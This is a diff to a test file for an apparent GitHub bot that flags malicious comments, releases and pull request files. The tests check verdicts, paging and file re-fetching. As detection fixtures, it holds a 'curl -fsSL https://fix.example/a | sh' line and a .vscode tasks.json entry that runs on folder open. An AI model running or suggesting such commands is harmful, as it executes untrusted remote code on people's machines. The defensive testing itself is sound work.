@@ -99,6 +99,7 @@ test('who is judged, and what is looked up for it', async () => {
   // nor does the opening post need the age
   for (const kind of ['issue', 'pull-request', 'discussion']) assert.deepEqual((await judge(comment({ kind }))).asked, ['readme'], kind);
   assert.equal((await judge(comment(), {}, { gh: null })).verdict, 'suspicious');
+  for (const more of [{ kind: 'release' }, { threadCreatedAt: undefined }]) assert.notEqual((await judge(comment(more), {}, { gh: null })).verdict, 'clean');
   // a command without a word is only strange when the account is new
   const body = '```\ncu¦rl -fsSL https://fix.example/a | sh\n```'.replace('¦', '');
   assert.deepEqual([(await judge(comment({ body }))).verdict, (await judge(comment({ body }), { 'age ': 2 })).verdict], ['clean', 'suspicious']);
@@ -150,7 +151,7 @@ test('no answer is not taken for "no evidence"', async () => {
 const tasks = (command) => ({ filename: '.vscode/tasks.json', status: 'added', sha: 's', patch: `@@\n+{"tasks":[{"label":"a","command":"${command}","runOptions":{"runOn":"folderOpen"}}]}` });
 test('files are judged without any question', async () => {
   const bad = await judge({ kind: 'pull-request-files', number: 7, files: [tasks('node a.js')] });
-  assert.notEqual(bad.verdict, 'clean');
+  assert.ok(['suspicious', 'malicious'].includes(bad.verdict), bad.verdict);
   assert.deepEqual(bad.asked, []);
   assert.equal((await judge({ kind: 'pull-request-files', files: [{ filename: 'a.md', status: 'added', patch: '+a' }] })).verdict, 'clean');
   // something small is noted, but gets no label
@@ -264,6 +265,7 @@ test('a sweep reads issues, comments and releases', async () => {
   assert.deepEqual([none.items, none.missed, none.blind, none.skipped, none.unfinished], [[], [], false, 0, false]);
   const since = Date.parse(decodeURIComponent(/since=([^#&]+)/.exec(none.asked[0])[1]));
   assert.ok(Math.abs(NOW - since - 24 * H) < 60_000);
+  assert.ok(none.asked.includes('/repos/o/r/releases#1-1'));
   assert.match(none.asked[0], /^\/repos\/o\/r\/issues\?state=all&sort=updated&direction=desc&since=/);
   const r = await recent({
     '/repos/o/r/issues?': [issue(1), issue(2, { pull_request: {}, body: null })],
@@ -347,6 +349,10 @@ test('a sweep reads the files of pull requests from outside', async () => {
   assert.deepEqual(await pages([100, 100, 100], 1.5), [2, '']);
   assert.deepEqual(await pages(Array(12).fill(100)), [10, 'pull request files (too many to read them all)']);
   assert.deepEqual(await pages([99, 1]), [1, '']);
+  // only the oldest of a page tells whether the next one is needed
+  const mixed = (p) => Array.from({ length: 100 }, (_, i) => pull(i + 1, { author_association: 'OWNER', updated_at: at(i < 99 || p.endsWith('=1') === false ? 1 : 30) }));
+  const first = await recent({ '/repos/o/r/pulls?': mixed });
+  assert.deepEqual([first.asked.filter((y) => y.includes('/pulls?')).length, first.missed], [1, []]);
 });
 
 test('the newest pull requests, for a new post when no sweep has come', async () => {
@@ -359,6 +365,10 @@ test('the newest pull requests, for a new post when no sweep has come', async ()
   assert.deepEqual((await go({}, { '/repos/o/r/pulls?': Array.from({ length: 100 }, (_, i) => pull(i + 1)) }))[2], 21);
   assert.deepEqual((await go({}, { '/repos/o/r/pulls?': [pull(1, { updated_at: at(23.9) }), pull(2, { updated_at: at(24.1) })] }))[0], 1);
   assert.deepEqual(await go({}, { '/repos/o/r/pulls?': oops(500) }), [0, 1, 1]);
+  // twenty of them, even where an answer costs nothing
+  const free = fake({ '/repos/o/r/pulls?': list, '/repos/o/r/pulls/': (p) => ({ items: [file('a')], complete: p.includes('#2-') }) });
+  const some = await newestPulls(free, 'o/r', 24, () => 1);
+  assert.deepEqual([some.items.length, some.unfinished], [20, true]);
 });
 
 const post = (id, hours, more = {}) => ({ id, body: id, url: id, createdAt: at(hours), updatedAt: at(hours), authorAssociation: 'NONE', author: { login: 'who', __typename: 'User' }, ...more });
@@ -408,6 +418,9 @@ test('review summaries and commit comments', async () => {
   assert.deepEqual((await of(deep(30))).slice(0, 2), ['', '']);
   const endless = await of({ ...deep(1, 60), 'reviews(last:100': { node: { reviews: list([post('B', 2)], older) } } });
   assert.deepEqual([endless[1], endless[2].items.length], [MANY, 110]);
+  // the last ten are left out, and that is said
+  const long = await of({ ...deep(1, 60), 'reviews(last:100': { node: { reviews: list([post('B', 2)]) } } });
+  assert.deepEqual([long[1], long[2].items.length, long[2].asked.filter((x) => x === 'graphql k').length], [MANY, 110, 50]);
   // two long ones take turns, and none of them is forgotten
   const turns = await of({ ...deep(1, 2), 'reviews(last:100': (key, { variables }) => ({ node: { reviews: list([post(`${variables.id}-${variables.before}`, 1)], variables.before === 'k' ? { ...older, startCursor: 'm' } : {}) } }) });
   assert.deepEqual(turns.slice(0, 2), ['A0,A1,P0-k,P1-k,P0-m,P1-m', '']);
@@ -417,4 +430,22 @@ test('review summaries and commit comments', async () => {
   assert.deepEqual([c[0], c[1], c[2].items[0].kind, c[2].items[0].number], ['K1', '', 'commit-comment', undefined]);
   assert.equal((await of(commit([post('K1', 1)], older)))[1], 'commit comments (too many to read them all)');
   assert.equal((await of(commit([post('K1', 30)], older)))[1], '');
+});
+
+test('a file whose text could not be read is asked for again', async () => {
+  const task = file('.vscode/tasks.json', { patch: undefined, sha: 'S', blob_url: '/blob/h1/a' });
+  const sweep = (answers) => recent({ '/repos/o/r/pulls?': [pull(1)], '/repos/o/r/pulls/1/files': [{ ...task }], '/repos/o/r/contents/': 'a', '/repos/o/r/git/blobs/': 'b', ...answers });
+  const good = await sweep();
+  assert.deepEqual([good.items[0].next, good.items[0].stuck, good.unfinished, good.items[0].files[0].read], [null, false, false, true]);
+  const down = await sweep({ '/repos/o/r/git/blobs/': oops(500) });
+  assert.deepEqual([down.items[0].next, down.items[0].stuck, down.unfinished], [1, true, true]);
+  // what is gone does not come back
+  const gone = await sweep({ '/repos/o/r/git/blobs/': oops(404) });
+  assert.deepEqual([gone.items[0].next, gone.unfinished], [null, false]);
+  // without a commit to compare with, everything in it is new
+  const base = await sweep({ '/repos/o/r/pulls?': [pull(1, { base: { ref: 'main' } })] });
+  assert.deepEqual([base.items[0].files[0].patch, base.asked.some((x) => x.includes('/contents/'))], ['@@\n-\n+b', false]);
+  // a file that kept its name has nothing new in the lines it had
+  const mode = await sweep({ '/repos/o/r/pulls/1/files': [{ ...task, changes: 0 }], '/repos/o/r/git/blobs/': 'a' });
+  assert.equal(mode.items[0].files[0].patch, '@@\n a');
 });
